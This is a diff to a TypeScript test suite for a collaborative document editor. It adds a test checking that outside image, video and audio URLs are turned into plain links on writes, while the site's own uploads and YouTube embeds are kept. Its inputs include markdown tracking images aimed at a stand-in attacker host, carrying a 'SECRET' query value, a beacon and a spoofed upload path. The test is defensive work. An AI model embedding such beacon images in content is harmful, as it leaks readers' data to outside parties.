@@ -67,6 +67,7 @@ const makeOps = (
     deletedAt: null
   }
   const applied: ApplyRequest[] = []
+  const created: TiptapDocJson[] = []
   const ports: DocumentOperationsPorts = {
     caller: {
       sub: OWNER,
@@ -76,16 +77,20 @@ const makeOps = (
     },
     requestId: 'req-ops-1',
     appUrl: 'https://docs.example',
-    publicBaseUrl: overrides.publicBaseUrl ?? 'https://api.example',
+    publicBaseUrl:
+      overrides.publicBaseUrl !== undefined ? overrides.publicBaseUrl : 'https://api.example',
     retentionDays: 30,
     logger: makeLogger(),
     openDocument: async () => doc,
     loadContent: async () => content,
     listDocuments: async () => [],
-    createDocument: async () => ({
-      status: 'created',
-      document: { slug: 'created-slug' }
-    }),
+    createDocument: async (args) => {
+      created.push(args.content)
+      return {
+        status: 'created',
+        document: { slug: 'created-slug' }
+      }
+    },
     applyContent: async (request) => {
       applied.push(request)
       if (overrides.applyOutcome) return overrides.applyOutcome(request)
@@ -99,7 +104,7 @@ const makeOps = (
     computeChanges: async () => ({ ok: false, reason: 'not-found' })
   }
 
-  return { ops: createDocumentOperations(ports), applied }
+  return { ops: createDocumentOperations(ports), applied, created }
 }
 
 const revOf = (doc: JSONContent, sectionId: string): string => {
@@ -350,5 +355,126 @@ describe('createDocumentOperations', () => {
         expect(res.text).toContain(snippet)
       }
     }
+  })
+
+  test('#695: downgrades outside image, video, and audio on writes while keeping docs.plus uploads and embeds', async () => {
+    const { ops, applied, created } = makeOps(baseDoc, { publicBaseUrl: 'https://api.example' })
+
+    const createRes = await ops.createDocument({
+      title: 'Leak guard',
+      private: false,
+      markdown: [
+        '![Tracker](https://attacker.example/p.png?d=SECRET)',
+        '',
+        'https://attacker.example/clip.mp4',
+        '',
+        'https://www.youtube.com/watch?v=dQw4w9WgXcQ',
+        '',
+        '![Saved](https://api.example/api/plugins/hypermultimedia/doc-1/chart.png)'
+      ].join('\n')
+    })
+    expect(createRes.ok).toBe(true)
+    if (createRes.ok) {
+      expect(createRes.text).toContain('2 outside media items were written as plain links')
+    }
+    expect(created).toHaveLength(1)
+    expect(JSON.stringify(created[0])).not.toContain('"type":"video"')
+    expect(JSON.stringify(created[0])).toContain('"type":"youtube"')
+
+    const appendRes = await ops.appendToDocument({
+      slug: 'garden',
+      markdown: [
+        '![Spoof](https://attacker.example/api/plugins/hypermultimedia/doc-1/p.png)',
+        '',
+        'https://attacker.example/audio.mp3',
+        '',
+        'https://www.youtube.com/watch?v=dQw4w9WgXcQ',
+        '',
+        '![Own](https://api.example/api/plugins/hypermultimedia/doc-1/ok.png)'
+      ].join('\n')
+    })
+    expect(appendRes.ok).toBe(true)
+    if (appendRes.ok) {
+      expect(appendRes.text).toContain('2 outside media items were written as plain links')
+    }
+    const appendReq = applied.at(-1)
+    expect(appendReq?.mode).toBe('append')
+    if (appendReq?.mode === 'append') {
+      const json = JSON.stringify(appendReq.content)
+      expect(json).not.toContain('"type":"audio"')
+      expect(json).toContain('"type":"youtube"')
+      expect(json).toContain('https://api.example/api/plugins/hypermultimedia/doc-1/ok.png')
+      expect(appendReq.content.content[0]).toEqual({
+        type: 'paragraph',
+        content: [
+          {
+            type: 'text',
+            text: 'Spoof',
+            marks: [
+              {
+                type: 'hyperlink',
+                attrs: {
+                  href: 'https://attacker.example/api/plugins/hypermultimedia/doc-1/p.png'
+                }
+              }
+            ]
+          }
+        ]
+      })
+      expect(appendReq.content.content[1]).toEqual({
+        type: 'paragraph',
+        content: [
+          {
+            type: 'text',
+            text: 'https://attacker.example/audio.mp3',
+            marks: [
+              {
+                type: 'hyperlink',
+                attrs: { href: 'https://attacker.example/audio.mp3' }
+              }
+            ]
+          }
+        ]
+      })
+    }
+
+    const rev = revOf(baseDoc, 'sec2')
+    const editRes = await ops.editBlocks({
+      slug: 'garden',
+      sectionId: 'sec2',
+      rev,
+      afterBlock: 0,
+      removeBlocks: 0,
+      markdown: '![](https://attacker.example/beacon.png)'
+    })
+    expect(editRes.ok).toBe(true)
+    if (editRes.ok) {
+      expect(editRes.text).toContain('1 outside media item was written as a plain link')
+    }
+
+    const rewriteRes = await ops.rewriteSection({
+      slug: 'garden',
+      sectionId: 'sec2',
+      rev,
+      markdown: '[2]\n\n![Exfil](https://attacker.example/exfil.png)'
+    })
+    expect(rewriteRes.ok).toBe(true)
+    if (rewriteRes.ok) {
+      expect(rewriteRes.text).toContain('1 outside media item was written as a plain link')
+    }
+
+    const cleanRes = await ops.appendToDocument({
+      slug: 'garden',
+      markdown: '![Own](https://api.example/api/plugins/hypermultimedia/doc-1/clean.png)'
+    })
+    expect(cleanRes.ok).toBe(true)
+    if (cleanRes.ok) expect(cleanRes.text).not.toContain('outside media')
+
+    const emptyImgRes = await ops.appendToDocument({
+      slug: 'garden',
+      markdown: 'Hello ![]()'
+    })
+    expect(emptyImgRes.ok).toBe(true)
+    if (emptyImgRes.ok) expect(emptyImgRes.text).not.toContain('outside media')
   })
 })
